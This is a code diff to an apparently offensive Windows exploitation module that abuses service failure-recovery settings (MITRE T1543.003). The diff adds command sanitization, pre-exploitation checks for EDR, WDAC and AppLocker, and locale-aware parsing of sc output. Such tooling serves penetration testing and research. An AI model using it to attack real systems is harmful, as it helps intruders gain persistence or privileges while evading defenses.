@@ -16,6 +16,7 @@ MITRE ATT&CK: T1543.003 (Create or Modify System Process: Windows Service)
 
 from __future__ import annotations
 
+import logging
 import re
 from datetime import UTC, datetime
 from typing import Any
@@ -34,6 +35,14 @@ from winxploit.core.module_result import (
     CheckResult,
     ModuleResult,
 )
+from winxploit.utils.defense_check import (
+    check_applocker_status,
+    check_edr_presence,
+    check_wdac_status,
+)
+from winxploit.utils.locale import parse_sc_query, sanitize_command_arg
+
+logger = logging.getLogger(__name__)
 
 
 class ServiceFailureAbuse(BaseModule):
@@ -169,8 +178,16 @@ class ServiceFailureAbuse(BaseModule):
 
         try:
             service_name = self.get_option("SERVICE_NAME")
-            command = self.get_option("COMMAND")
+            raw_command = self.get_option("COMMAND")
             auto_select = self.get_option("AUTO_SELECT")
+
+            # Sanitize command to prevent injection
+            try:
+                command = sanitize_command_arg(raw_command)
+            except ValueError as ve:
+                return ModuleResult.failure(
+                    error=f"COMMAND option contains unsafe content: {ve}"
+                )
 
             # -- Resolve target --------------------------------------------------
             if not service_name and auto_select:
@@ -335,6 +352,46 @@ class ServiceFailureAbuse(BaseModule):
         except Exception:
             return False
 
+    async def pre_flight_checks(self, session: Any) -> list[str]:
+        """Check for EDR, WDAC, and AppLocker before exploitation."""
+        warnings: list[str] = []
+
+        try:
+            edr_products = await check_edr_presence(session)
+            if edr_products:
+                warnings.append(
+                    f"EDR/AV detected: {', '.join(edr_products)} — "
+                    "service failure config changes and spawned processes "
+                    "may trigger alerts"
+                )
+        except Exception as exc:
+            logger.debug("EDR pre-flight check failed: %s", exc)
+
+        try:
+            wdac_enforced = await check_wdac_status(session)
+            if wdac_enforced:
+                warnings.append(
+                    "WDAC is enforcing — failure recovery commands may be "
+                    "blocked if they launch unsigned binaries"
+                )
+        except Exception as exc:
+            logger.debug("WDAC pre-flight check failed: %s", exc)
+
+        try:
+            applocker_enabled, applocker_rules = await check_applocker_status(
+                session
+            )
+            if applocker_enabled:
+                exe_rules = applocker_rules.get("Exe", 0)
+                warnings.append(
+                    f"AppLocker is enforcing ({exe_rules} Exe rules) — "
+                    "failure recovery commands may be blocked by policy"
+                )
+        except Exception as exc:
+            logger.debug("AppLocker pre-flight check failed: %s", exc)
+
+        return warnings
+
     # ======================================================================
     # Helpers
     # ======================================================================
@@ -355,7 +412,13 @@ class ServiceFailureAbuse(BaseModule):
     ) -> dict[str, Any]:
         """Parse the output of ``sc qfailure <service>`` into a dict.
 
-        Returns a dict with keys: ``reset_period``, ``actions``, ``command``.
+        Uses locale-resilient matching: field names vary across Windows
+        locales (e.g. ``RESET_PERIOD`` in English, ``ZURÜCKSETZUNGSZEITRAUM``
+        in German, ``PÉRIODE_DE_RÉINITIALISATION`` in French).  We match
+        by pattern keywords instead of exact strings.
+
+        Returns a dict with keys: ``reset_period``, ``actions``, ``command``,
+        ``reboot_msg``.
         """
         config: dict[str, Any] = {
             "reset_period": "",
@@ -370,34 +433,40 @@ class ServiceFailureAbuse(BaseModule):
         if rc != 0 or not stdout:
             return config
 
+        # Locale-aware field keyword sets (uppercase for comparison).
+        _RESET_KEYWORDS = ("RESET_PERIOD", "ZURÜCKSETZUNG", "PÉRIODE", "PERIODO")
+        _REBOOT_KEYWORDS = ("REBOOT_MESSAGE", "NEUSTART", "REDÉMARRAGE", "REINICIO")
+        _COMMAND_KEYWORDS = ("COMMAND_LINE", "BEFEHLSZEILE", "LIGNE_DE_COMMANDE", "LÍNEA_DE_COMANDO")
+        _ACTION_KEYWORDS = ("FAILURE_ACTIONS", "FEHLERAKTIONEN", "ACTIONS_EN_CAS", "ACCIONES_DE_ERROR")
+
         for line in stdout.splitlines():
             line = line.strip()
-            if not line:
+            if not line or ":" not in line:
                 continue
 
-            if line.upper().startswith("RESET_PERIOD"):
-                val = line.split(":", 1)[1].strip() if ":" in line else ""
+            field_upper = line.split(":", 1)[0].strip().upper()
+            val = line.split(":", 1)[1].strip()
+
+            if any(kw in field_upper for kw in _RESET_KEYWORDS):
                 config["reset_period"] = val
-            elif line.upper().startswith("REBOOT_MESSAGE"):
-                val = line.split(":", 1)[1].strip() if ":" in line else ""
+            elif any(kw in field_upper for kw in _REBOOT_KEYWORDS):
                 config["reboot_msg"] = val
-            elif line.upper().startswith("COMMAND_LINE"):
-                val = line.split(":", 1)[1].strip() if ":" in line else ""
+            elif any(kw in field_upper for kw in _COMMAND_KEYWORDS):
                 config["command"] = val
-            elif line.upper().startswith("FAILURE_ACTIONS"):
-                val = line.split(":", 1)[1].strip() if ":" in line else ""
+            elif any(kw in field_upper for kw in _ACTION_KEYWORDS):
                 config["actions"] = val
 
         # Also parse individual action lines (e.g., "RESTART -- Delay = 60000 ...")
         action_lines: list[str] = []
         capture = False
         for line in stdout.splitlines():
-            line = line.strip()
-            if "FAILURE_ACTIONS" in line.upper():
+            stripped = line.strip()
+            field_upper = stripped.upper()
+            if any(kw in field_upper for kw in _ACTION_KEYWORDS):
                 capture = True
                 continue
-            if capture and line and "--" in line:
-                action_lines.append(line.strip())
+            if capture and stripped and "--" in stripped:
+                action_lines.append(stripped)
 
         if action_lines:
             config["action_details"] = action_lines
@@ -488,6 +557,8 @@ class ServiceFailureAbuse(BaseModule):
     ) -> list[str]:
         """Find services whose failure configuration can be modified.
 
+        Uses :func:`parse_sc_query` for locale-aware service name extraction.
+
         Returns a list of service names.
         """
         modifiable: list[str] = []
@@ -498,13 +569,8 @@ class ServiceFailureAbuse(BaseModule):
         if rc != 0 or not stdout:
             return modifiable
 
-        service_names: list[str] = []
-        for line in stdout.splitlines():
-            line = line.strip()
-            if line.startswith("SERVICE_NAME:"):
-                name = line.split(":", 1)[1].strip()
-                if name:
-                    service_names.append(name)
+        services = parse_sc_query(stdout)
+        service_names = [svc.name for svc in services if svc.name]
 
         for svc_name in service_names:
             if await self._can_modify_failure_config(session, svc_name):
